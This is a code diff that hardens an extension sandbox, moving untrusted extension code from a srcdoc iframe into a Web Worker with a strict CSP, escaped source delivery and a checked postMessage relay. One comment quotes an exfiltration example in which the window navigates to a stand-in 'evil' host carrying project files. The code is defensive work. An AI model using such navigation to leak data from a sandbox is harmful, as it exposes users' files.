@@ -1,16 +1,17 @@
-// Opaque-origin srcdoc iframe sandbox for custom extensions (per security spec):
+// Opaque-origin srcdoc iframe sandbox for custom extensions:
 // - sandbox="allow-scripts" ONLY (no allow-same-origin => opaque null origin, zero cookie/storage access)
-// - Strict CSP: default-src 'none'; script-src 'unsafe-inline' 'unsafe-eval'; style-src 'unsafe-inline'; connect-src 'none'; img-src data:
-// - Extension code is delivered over postMessage after boot (never interpolated into <script>, eliminating </script> breakout)
-// - Strict e.source === iframe.contentWindow check on every postMessage
-// - Host enforces declared permissions + user's live project role on every call
+// - Extension code runs in a dedicated Worker inside that iframe, never in the iframe window itself.
+//   A window can navigate itself (location.href = 'https://evil/?' + files), which no CSP blocks;
+//   a Worker has no navigable location, and inherits the frame's CSP, so connect-src 'none' and
+//   script-src without hosts block fetch/XHR/WebSocket/EventSource/importScripts.
+// - Extension code is delivered over postMessage after boot (never interpolated into <script>)
+// - Strict e.source checks on every postMessage hop; host enforces permissions + live project role.
 
-export const SANDBOX_CSP = "default-src 'none'; script-src 'unsafe-inline' 'unsafe-eval'; style-src 'unsafe-inline'; connect-src 'none'; img-src data:;";
+export const SANDBOX_CSP = "default-src 'none'; script-src 'unsafe-inline' 'unsafe-eval'; worker-src blob:; style-src 'unsafe-inline'; connect-src 'none'; img-src data:;";
 
-export function buildSrcdoc() {
-  return `<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="${SANDBOX_CSP}"></head><body><script>
-(function() {
-  const send = (type, payload) => parent.postMessage({ __kilnExt: true, type, payload }, '*');
+// Runs inside the Worker. `send` reaches the host through the iframe relay.
+const WORKER_SRC = `(function() {
+  const send = (type, payload) => postMessage({ __kilnExt: true, type, payload });
   const handlers = new Map();
   let reqSeq = 1;
   let booted = false;
@@ -50,7 +51,7 @@ export function buildSrcdoc() {
     },
   };
 
-  window.addEventListener('message', (ev) => {
+  self.addEventListener('message', (ev) => {
     const msg = ev.data;
     if (!msg || !msg.__kilnHost) return;
     if (msg.type === 'boot' && !booted) {
@@ -77,6 +78,26 @@ export function buildSrcdoc() {
   });
 
   send('bootReady', {});
+})();`;
+
+export function buildSrcdoc() {
+  // JSON + escaped "<" so the worker source can never close the <script> element.
+  const src = JSON.stringify(WORKER_SRC).replace(/</g, '\\u003c');
+  return `<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="${SANDBOX_CSP}"></head><body><script>
+(function() {
+  let w;
+  try {
+    w = new Worker(URL.createObjectURL(new Blob([${src}], { type: 'text/javascript' })));
+  } catch (err) {
+    parent.postMessage({ __kilnExt: true, type: 'error', payload: { message: 'Extension sandbox could not start: ' + (err && err.message || err) } }, '*');
+    return;
+  }
+  w.onmessage = (ev) => parent.postMessage(ev.data, '*');
+  w.onerror = (ev) => { ev.preventDefault(); parent.postMessage({ __kilnExt: true, type: 'error', payload: { message: String(ev.message || 'Worker error') } }, '*'); };
+  window.addEventListener('message', (ev) => {
+    if (ev.source !== parent || !ev.data || !ev.data.__kilnHost) return;
+    w.postMessage(ev.data);
+  });
 })();
 <\/script></body></html>`;
 }
